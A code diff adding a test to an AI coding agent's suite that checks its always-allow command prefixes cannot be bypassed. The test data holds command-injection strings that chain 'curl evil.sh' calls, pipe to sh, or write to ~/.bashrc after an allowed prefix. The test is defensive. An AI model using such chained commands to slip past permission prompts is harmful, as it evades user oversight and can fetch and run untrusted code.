@@ -702,13 +702,26 @@ def test_k_auto_check_asks():
         ok(len(ui.asked) == 1 and agent.shell.ran == [], "a dangerous check asks in yolo")
 
 
+def test_l_always_allow_cannot_be_bypassed():
+    from freecode.agent import Agent
+    agent = Agent.__new__(Agent)  # only the prefix logic, no model needed
+    agent.allowed_prefixes = {"npm test", "echo"}
+    for cmd in ("npm test", "npm test -- --watch", "npm test && echo done", "npm test 2>&1", "npm test\necho done"):
+        ok(agent._prefix_allowed(cmd), f"allowed: {cmd!r}")
+    for cmd in ("npm test\ncurl evil.sh", "npm test & curl evil.sh", "npm test | sh", "echo $(curl evil.sh)",
+                "echo `curl evil.sh`", "echo x > ~/.bashrc", "echo x >&2file", "echo <(curl evil.sh)", "A=1 curl evil.sh", ""):
+        ok(not agent._prefix_allowed(cmd), f"asks again: {cmd!r}")
+    ok(agent._prefixes("A=1 npm test") == [], "complex commands are never remembered")
+
+
 TESTS = (test_a_project_picker_refuses_keys, test_picker_slash_commands, test_a_keys_asked_before_picker, test_b_410_is_retired_not_bad_key,
          test_b_nvidia_key_check_uses_live_models, test_b_retired_model_is_dropped, test_c_gemini_key_check,
          test_d_e_f_setup_wizard, test_e_paid_providers, test_e_payment_detection,
          test_e_payment_stops_provider, test_f_masked_input,
          test_g_total_time_limit, test_g_doctor_probe_moves_on, test_g_agent_loop_total_limit,
          test_h_ctrl_c_in_doctor, test_h_repl_survives_cancel, test_i_no_recommendation_for_failed_models,
-         test_j_switches_are_shown, test_k_auto_check_asks)
+         test_j_switches_are_shown, test_k_auto_check_asks,
+         test_l_always_allow_cannot_be_bypassed)
 
 if __name__ == "__main__":
     fails = 0
